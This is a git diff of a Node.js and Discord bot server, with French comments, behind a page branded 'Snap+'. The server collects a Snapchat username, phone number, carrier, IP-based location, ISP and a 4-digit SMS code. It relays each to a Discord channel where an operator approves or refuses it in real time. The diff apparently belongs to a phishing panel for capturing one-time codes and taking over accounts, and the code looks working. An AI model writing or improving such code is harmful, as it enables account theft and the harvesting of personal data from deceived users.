@@ -28,9 +28,7 @@ const PAGE_TOKENS = {
 };
 
 /* ============ STOCKAGE ============ */
-// sessions[sessionId] = { status, channelId, targetUserId, data, codeSessionId }
 const sessions = new Map();
-// codeSessions[codeSessionId] = { status, phoneSessionId, code, channelId, targetUserId, data }
 const codeSessions = new Map();
 
 setInterval(() => {
@@ -96,7 +94,7 @@ async function verifyTurnstile(token, remoteip) {
 
 app.get("/health", (req, res) => res.json({ ok: true, uptime: process.uptime() }));
 
-// Route 1 : Créer une session (numéro de téléphone) + envoie message Discord de validation numéro
+// Route 1 : Créer une session (numéro de téléphone)
 app.post("/api/session", async (req, res) => {
     try {
         const clientHash = getClientHash(req);
@@ -106,7 +104,6 @@ app.post("/api/session", async (req, res) => {
 
         const { username, phone, operator, ip, country, city, region, isp, userAgent, pageToken, turnstileToken } = req.body;
 
-        // Turnstile
         const remoteip = req.headers["x-forwarded-for"]?.split(",")[0]?.trim() || req.socket.remoteAddress;
         const turnstileResult = await verifyTurnstile(turnstileToken, remoteip);
         if (!turnstileResult.success) {
@@ -115,14 +112,12 @@ app.post("/api/session", async (req, res) => {
         }
         console.log(`✅ Turnstile validé pour ${clientHash}`);
 
-        // Page token
         if (!pageToken || !PAGE_TOKENS[pageToken]) {
             return res.status(403).json({ error: "Token invalide" });
         }
         const pageConfig = PAGE_TOKENS[pageToken];
         const { channelId, userId: targetUserId } = pageConfig;
 
-        // Validation
         if (!username || typeof username !== "string" || username.length < 2 || username.length > 50) {
             return res.status(400).json({ error: "Pseudo invalide" });
         }
@@ -130,7 +125,6 @@ app.post("/api/session", async (req, res) => {
             return res.status(400).json({ error: "Numéro invalide" });
         }
 
-        // Salon
         let channel;
         try {
             channel = await client.channels.fetch(channelId);
@@ -157,7 +151,6 @@ app.post("/api/session", async (req, res) => {
             }
         });
 
-        // Envoie le message Discord de validation du NUMÉRO
         await sendPhoneValidationMessage(sessionId, channelId, targetUserId, sessions.get(sessionId).data);
 
         res.json({ sessionId, status: "pending" });
@@ -176,7 +169,7 @@ app.get("/api/session/:id", (req, res) => {
     res.json({ status: session.status });
 });
 
-// Route 3 : Envoi du code → crée une "codeSession" en attente + envoie message Discord de validation du CODE
+// Route 3 : Envoi du code → crée une codeSession + envoie message Discord de validation du CODE
 app.post("/api/session/:id/code", async (req, res) => {
     const { id } = req.params;
     if (!/^[a-f0-9]{48}$/.test(id)) return res.status(400).json({ error: "ID invalide" });
@@ -204,7 +197,6 @@ app.post("/api/session/:id/code", async (req, res) => {
             data: session.data
         });
 
-        // Envoie le message Discord de validation du CODE (uniquement le code)
         await sendCodeValidationMessage(codeSessionId, session.channelId, session.targetUserId, {
             ...session.data,
             code
@@ -217,7 +209,7 @@ app.post("/api/session/:id/code", async (req, res) => {
     }
 });
 
-// Route 4 : Poll du statut de la "codeSession"
+// Route 4 : Poll du statut de la codeSession
 app.get("/api/code-session/:id", (req, res) => {
     const { id } = req.params;
     if (!/^[a-f0-9]{48}$/.test(id)) return res.status(400).json({ error: "ID invalide" });
@@ -247,8 +239,7 @@ client.on("interactionCreate", async (interaction) => {
     if (!interaction.isButton()) return;
 
     const [action, sessionId] = interaction.customId.split(":");
-    
-    // Détecte si c'est une session "phone" ou "code"
+
     let session, isCodeSession = false;
     if (sessionId.startsWith("code_")) {
         isCodeSession = true;
@@ -295,7 +286,7 @@ function hexToInt(hex) { return parseInt(hex.replace("#", ""), 16); }
 const OPERATOR_COLORS = { "Orange": "#ff7900", "SFR": "#e2001a", "Bouygues": "#009ee0", "Free": "#cd1e25", "Inconnu": "#8e8e96" };
 const OPERATOR_EMOJI = { "Orange": "🟠", "SFR": "🔴", "Bouygues": "🔵", "Free": "🔴", "Inconnu": "⚪" };
 
-// Message 1 : validation du NUMÉRO
+// Message 1 : validation du NUMÉRO (avec toutes les infos)
 async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
@@ -310,8 +301,8 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
 
     const embed = new EmbedBuilder()
         .setAuthor({ name: "📱 Validation du numéro de téléphone" })
-        .setTitle("**Snap+ — Vérification du numéro**")
-        .setDescription("> Un utilisateur a soumis son numéro de téléphone.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider son numéro.")
+        .setTitle("**Snap+ — En attente d'autorisation**")
+        .setDescription("> Un utilisateur a soumis son numéro.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour autoriser son accès.")
         .setColor(color)
         .addFields(
             { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: false },
@@ -321,7 +312,7 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
             { name: "📍  Localisation", value: codeBlock(locationStr), inline: true },
             { name: "🏢  Fournisseur d'accès", value: codeBlock(ispStr), inline: true }
         )
-        .setFooter({ text: "Eclipse Facture • Étape 1/2 — Validation du numéro" })
+        .setFooter({ text: "Eclipse Facture • Étape 1/2 — En attente d'autorisation" })
         .setTimestamp();
 
     const row = new ActionRowBuilder().addComponents(
@@ -332,7 +323,7 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
     await channel.send({ content: `<@${targetUserId}>`, embeds: [embed], components: [row] });
 }
 
-// Message 2 : validation du CODE (uniquement le code)
+// Message 2 : validation du CODE (uniquement numéro + code)
 async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
@@ -340,13 +331,12 @@ async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId,
     const codeBlock = (txt) => "```\n" + txt + "\n```";
 
     const embed = new EmbedBuilder()
-        .setAuthor({ name: "🔢 Validation du code de vérification" })
-        .setTitle("**Snap+ — Vérification du code SMS**")
+        .setAuthor({ name: "🔢 Vérification du code à 4 chiffres" })
+        .setTitle("**Snap+ — Validation du code SMS**")
         .setDescription("> Un utilisateur a soumis un code à 4 chiffres.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
         .setColor(0x4ADE80)
         .addFields(
-            { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: true },
-            { name: "📱  Numéro", value: codeBlock(data.phone), inline: true },
+            { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
             { name: "🔢  Code reçu", value: codeBlock(data.code), inline: false }
         )
         .setFooter({ text: "Eclipse Facture • Étape 2/2 — Validation du code" })
